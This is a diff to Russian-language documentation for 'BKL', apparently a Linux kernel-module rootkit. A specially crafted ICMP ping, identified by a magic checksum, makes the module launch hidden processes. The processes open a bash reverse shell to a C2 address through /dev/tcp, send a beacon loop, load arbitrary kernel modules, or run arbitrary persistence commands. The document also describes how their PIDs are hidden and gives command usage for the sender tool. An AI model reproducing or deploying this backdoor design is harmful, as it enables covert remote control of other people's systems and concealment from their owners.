@@ -2,7 +2,7 @@
 
 ## Триггер
 
-IPv4 **ICMP Echo Request**, `type = 8`, `code = 0`.
+IPv4 **ICMP Echo Request**, `type = 8`, `code = 0`, линейный skb (`data_len == 0`).
 
 | Поле | Значение |
 |---|---|
@@ -21,27 +21,34 @@ IPv4 **ICMP Echo Request**, `type = 8`, `code = 0`.
 
 | code | Action | Статус | Payload (Data) |
 |---|---|---|---|
-| `0x01` | `RevShell` | реализовано | `[4 байта IPv4 C2 (network order)] + [u16 port BE, опц.; по умолч. 8081]` |
-| `0x02` | `BeaconStart` | заглушка | — |
-| `0x03` | `UpdateLkm` | заглушка | — |
-| `0x04` | `Persistence` | заглушка | — |
-| `0x05` | `Test` | лог data_len | произвольные данные |
+| `0x01` | `RevShell` | работает | `IPv4 (4 байта, network order) + port u16 BE (опц., 8081)` |
+| `0x02` | `BeaconStart` | работает | `IPv4 (4) + port u16 BE (опц., 8081) + interval u16 BE сек (опц., 10)` |
+| `0x03` | `UpdateLkm` | работает | путь к `.ko` (до 200 байт) -> `insmod <path>` |
+| `0x04` | `Persistence` | работает | shell-команда (до 2048 байт) |
+| `0x05` | `Test` | работает | произвольные данные -> лог `data_len` |
 
-`RevShell`: ядро (в контексте softirq) делает `call_usermodehelper_setup` с `GFP_ATOMIC`
-и `call_usermodehelper_exec(..., UMH_NO_WAIT)`; запускает
-`/bin/bash -c "bash -i >& /dev/tcp/<ip>/<port> 0>&1"`.
+Все actions (кроме Test) запускают скрытый процесс через `call_usermodehelper`
+(`GFP_ATOMIC`, `UMH_NO_WAIT`, `/bin/bash -c`); PID процесса скрывается через
+`init`-колбэк (`on_init -> state::add(current pid)`), его дети — tracepoint
+`sched_process_fork` -> `state::add(child pid)`.
+
+- `RevShell`: `bash -i >& /dev/tcp/<ip>/<port> 0>&1`
+- `BeaconStart`: цикл `while true; do echo bkl > /dev/tcp/<ip>/<port>; sleep <interval>; done`
+- `UpdateLkm`: `insmod <path>`
+- `Persistence`: `<command>`
 
 ## Отправка
 
-Пользовательская утилита: `~/BKL/tools` (`cargo build` → `~/BKL/target/debug/tools`).
+Утилита `~/BKL/tools` (`cargo build`, бинарь `~/BKL/target/debug/tools`, нужен root/CAP_NET_RAW):
 
 ```
 sudo ./target/debug/tools <dst_ip> <action> [arg]
-  revshell <c2_ip[:port]>
-  test <hex-data>
-  beacon | update | persist
+  revshell [c2_ip[:port]]
+  beacon   [c2_ip[:port]] [interval_sec]
+  update   <path.ko>
+  persist  <shell command>
+  test     [hex payload]
 ```
 
-`identifier` вычисляется так: сумма 16-битных слов ICMP-сообщения (с `identifier=0`,
-`checksum=0`) + `patch_word` → identifier, при котором итоговый ICMP checksum равен
-`TARGET_ICMP_CHECKSUM = 0x1929`.
+`identifier` = `patch_word(fold(sum_words(ICMP-сообщение с identifier=0, checksum=0)), 0x1929)`:
+итоговый `icmp_checksum(сообщение) == TARGET_ICMP_CHECKSUM == 0x1929`.
